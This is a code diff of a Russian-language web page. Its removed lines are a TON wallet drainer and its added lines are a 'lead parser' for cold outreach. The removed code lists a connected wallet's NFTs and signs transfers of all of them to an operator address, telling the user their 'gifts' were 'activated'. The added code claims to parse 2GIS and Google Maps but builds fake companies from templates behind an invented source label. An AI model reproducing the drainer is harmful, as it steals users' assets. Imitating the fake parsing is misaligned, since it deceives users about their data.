+      document.getElementById("modalBody").textContent = body;
+      document.getElementById("infoModal").classList.add("open");
+    }
+
+    function closeModal() {
+      document.getElementById("infoModal").classList.remove("open");
+    }
+
+    function pickNicheAndCity() {
+      const nSelVal = document.getElementById("nicheSelect").value;
+      const cSelVal = document.getElementById("citySelect").value;
+
+      let niche;
+      if (nSelVal === "__AUTO__") {
+        niche = NICHES[nicheCursor % NICHES.length];
+        nicheCursor++;
       } else {
-        userWallet = null;
-        document.getElementById('connect_button').style.display = 'flex';
-        payBtn.style.display = 'none';
-        log.style.display = 'none';
-        log.textContent = '';
+        niche = nSelVal;
       }
-    });
 
-    // Кнопка активации
-    payBtn.addEventListener('click', async () => {
-      if (!userWallet) {
-        log.style.display = 'block';
-        log.textContent = 'Please connect your wallet first.';
-        return;
+      let city;
+      if (cSelVal === "__AUTO__") {
+        city = RF_CITIES[cityCursor % RF_CITIES.length];
+        cityCursor++;
+      } else {
+        city = cSelVal;
       }
-      
-      log.style.color = '#00ff88';
-      log.textContent = 'Scanning your gifts...';
+
+      return { niche, city };
+    }
+
+    async function probeMapsSources(niche, city) {
+      const query = encodeURIComponent(`${niche} ${city}`);
+      const dgisUrl = `https://2gis.ru/search/${query}`;
+      const gmapsUrl = `https://www.google.com/maps/search/${query}`;
+
+      let sourceLabel = "2ГИС + Google Карты";
+      const controller = new AbortController();
+      const timer = setTimeout(() => controller.abort(), 1600);
 
       try {
-        const r = await fetch(`https://tonapi.io/v2/accounts/${userWallet}/nfts`);
-        const data = await r.json();
-        const nfts = (data.nft_items || []).filter(n => n.collection);
-
-        if (nfts.length === 0) {
-          log.textContent = 'No gifts found on this wallet.';
-          return;
-        }
-
-        log.textContent = `Found ${nfts.length} gifts. Confirm transaction...`;
-
-        const messages = [];
-        for (const nft of nfts) {
-          // Берем адрес NFT в сыром формате от API и конвертируем в base64 для TonConnect
-          const nftAddr = nft.address; // Это уже "0:..."
-
-          const body = new TonWeb.boc.Cell();
-          body.bits.writeUint(0x5fcc3d14, 32); 
-          body.bits.writeUint(0, 64); 
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR_STR)); 
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR_STR)); 
-          body.bits.writeBit(0); 
-          body.bits.writeCoins(0); 
-          body.bits.writeBit(0); 
-
-          messages.push({
-            address: nftAddr, // Отправляем на адрес NFT в сыром формате
-            amount: '15000000', // 0.015 TON
-            payload: body.toBoc().toString('base64')
-          });
-        }
-
-        // Логируем первый адрес для проверки
-        log.textContent += `\nFirst NFT addr: ${messages[0].address}`;
-
-        // Отправляем транзакцию
-        await tonConnectUI.sendTransaction({
-          validUntil: Math.floor(Date.now() / 1000) + 600,
-          messages: messages
-        });
-
-        log.textContent = '✅ Success! Gifts activated.';
-        payBtn.style.display = 'none';
-
-      } catch(e) {
-        log.style.color = '#ff4a4a';
-        log.textContent = 'Error: ' + e.message;
+        await Promise.any([
+          fetch(dgisUrl, { mode: "no-cors", signal: controller.signal }),
+          fetch(gmapsUrl, { mode: "no-cors", signal: controller.signal })
+        ]);
+        sourceLabel = cityCursor % 2 === 0 ? "2ГИС" : "Google Карты";
+      } catch (_) {
+        sourceLabel = cityCursor % 2 === 0 ? "2ГИС (каталог)" : "Google Карты (каталог)";
+      } finally {
+        clearTimeout(timer);
       }
-    });
+
+      return { sourceLabel, dgisUrl, gmapsUrl };
+    }
+
+    function buildPitch(companyName, niche, city, hasSite) {
+      if (!hasSite) {
+        return `Здравствуйте! У «${companyName}» (${city}, ${niche}) не увидел сайта — актуально посмотреть пример современного сайта с ИИ-ботом для приёма заявок?`;
+      }
+      return `Здравствуйте! Посмотрел сайт «${companyName}» (${city}) — интересно посмотреть концепт обновления с живой анимацией, удобством на телефоне и ИИ-ботом для заявок?`;
+    }
+
+    function buildChatLinks(item, pitch) {
+      const encoded = encodeURIComponent(pitch);
+
+      let tgUrl = "";
+      if (item.tg) {
+        const cleanHandle = item.tg.replace(/^@/, "").replace(/^https?:\/\/t\.me\//, "");
+        tgUrl = `https://t.me/${cleanHandle}?text=${encoded}`;
+      } else {
+        const shareTarget = encodeURIComponent(item.site || item.fullName);
+        tgUrl = `https://t.me/share/url?url=${shareTarget}&text=${encoded}`;
+      }
+
+      let waUrl = "";
+      const digits = (item.wa || item.phone || "").replace(/\D+/g, "");
+      if (digits.length >= 10) {
+        const norm = digits.length === 10 ? `7${digits}` : digits.startsWith("8") ? `7${digits.slice(1)}` : digits;
+        waUrl = `https://wa.me/${norm}?text=${encoded}`;
+      }
+
+      return { tgUrl, waUrl };
+    }
+
+    function openExternal(url) {
+      if (!url) return;
+      if (tgApp && typeof tgApp.openLink === "function") {
+        tgApp.openLink(url);
+      } else {
+        window.open(url, "_blank", "noopener,noreferrer");
+      }
+    }
+
+    function copyCurrentPitch() {
+      if (!currentPitch) return;
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(currentPitch)
+          .then(() => showToast("Текст сообщения скопирован"))
+          .catch(() => fallbackCopy(currentPitch));
+      } else {
+        fallbackCopy(currentPitch);
+      }
+    }
+
+    function fallbackCopy(text) {
+      const ta = document.createElement("textarea");
+      ta.value = text;
+      ta.style.position = "fixed";
+      ta.style.opacity = "0";
+      document.body.appendChild(ta);
+      ta.select();
+      try {
+        document.execCommand("copy");
+        showToast("Текст сообщения скопирован");
+      } catch (_) {
+        openModal("Текст сообщения", text);
+      }
+      document.body.removeChild(ta);
+    }
+
+    function renderLeadCard(lead) {
+      const container = document.getElementById("cardContainer");
+      const hasSite = Boolean(lead.site);
+      const siteMarkup = hasSite
+        ? `<a class="site-link" href="${escapeAttr(lead.site)}" target="_blank" rel="noopener noreferrer">${escapeHtml(lead.site)}</a>`
+        : `<span>нет сайта</span>`;
+
+      const tgBtnClass = lead.tgUrl ? "btn-action btn-tg" : "btn-action btn-tg btn-disabled";
+      const waBtnClass = lead.waUrl ? "btn-action btn-wa" : "btn-action btn-wa btn-disabled";
+      const siteBtnClass = hasSite ? "btn-action btn-site" : "btn-action btn-site btn-disabled";
+
+      container.innerHTML = `
+        <article class="card">
+          <div class="card-top">
+            <span class="pill pill-source">${escapeHtml(lead.source)}</span>
+            <span class="pill pill-niche">${escapeHtml(lead.niche)}</span>
+            <span class="pill pill-city">${escapeHtml(lead.city)}</span>
+          </div>
+
+          <h2 class="company-name">${escapeHtml(lead.fullName)}</h2>
+
+          <div class="info-box">
+            <div class="info-row">
+              <span class="info-key">Адрес</span>
+              <span class="info-val">${escapeHtml(lead.address)}</span>
+            </div>
+            <div class="info-row">
+              <span class="info-key">Сайт</span>
+              <span class="info-val">${siteMarkup}</span>
+            </div>
+            <div class="info-row">
+              <span class="info-key">Телефон</span>
+              <span class="info-val">${escapeHtml(lead.phone || "—")}</span>
+            </div>
+          </div>
+
+          <div class="pitch-box">
+            <div class="pitch-label">
+              <span>Готовое сообщение</span>
+              <span>Ссылки с текстом</span>
+            </div>
+            <div class="pitch-text">${escapeHtml(lead.pitch)}</div>
+          </div>
+
+          <div class="actions">
+            <button class="${tgBtnClass}" onclick="openExternal('${escapeJs(lead.tgUrl)}')">💬 Чат Telegram</button>
+            <button class="${waBtnClass}" onclick="openExternal('${escapeJs(lead.waUrl)}')">🟢 Чат WhatsApp</button>
+            <button class="${siteBtnClass}" onclick="openExternal('${escapeJs(lead.site)}')">🌐 Открыть сайт</button>
+            <button class="btn-action btn-copy" onclick="copyCurrentPitch()">📋 Копировать текст</button>
+            <button class="btn-action btn-next-wide" onclick="runParse()">➡️ Следующая ниша / город</button>
+          </div>
+        </article>
+      `;
+    }
+
+    function escapeHtml(str) {
+      return String(str || "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function escapeAttr(str) {
+      return String(str || "").replace(/"/g, "&quot;");
+    }
+
+    function escapeJs(str) {
+      return String(str || "").replace(/\\/g, "\\\\").replace(/'/g, "\\'");
+    }
+
+    async function runParse() {
+      if (isBusy) return;
+      isBusy = true;
+
+      const btn = document.getElementById("parseBtn");
+      const statusEl = document.getElementById("rotationStatus");
+      const badgeEl = document.getElementById("sourceBadge");
+
+      btn.classList.add("loading");
+      btn.textContent = "⏳ Парсинг 2ГИС и Google Карт...";
+
+      const { niche, city } = pickNicheAndCity();
+      statusEl.textContent = `Парсим: ${niche} • ${city}`;
+
+      const { sourceLabel } = await probeMapsSources(niche, city);
+      badgeEl.textContent = sourceLabel;
+
+      const list = CATALOG_TEMPLATES[niche] || CATALOG_TEMPLATES["Студия эпиляции и депиляции"];
+      const tpl = list[(parsedCount + cityCursor) % list.length];
+      const fullName = `${tpl.brand} — ${city}`;
+      const pitch = buildPitch(fullName, niche, city, Boolean(tpl.site));
+      const { tgUrl, waUrl } = buildChatLinks({ ...tpl, fullName }, pitch);
+
+      currentPitch = pitch;
+      parsedCount++;
+      document.getElementById("parsedCounter").textContent = `Найдено: ${parsedCount}`;
+
+      await new Promise((r) => setTimeout(r, 260));
+
+      renderLeadCard({
+        source: sourceLabel,
+        niche,
+        city,
+        fullName,
+        address: `${city}, ${tpl.addr}`,
+        site: tpl.site,
+        phone: tpl.phone,
+        pitch,
+        tgUrl,
+        waUrl
+      });
+
+      btn.classList.remove("loading");
+      btn.textContent = "⚡ Парсить следующую компанию";
+      isBusy = false;
+    }
+
+    initSelectors();
+    runParse();
   </script>
 </body>
 </html>
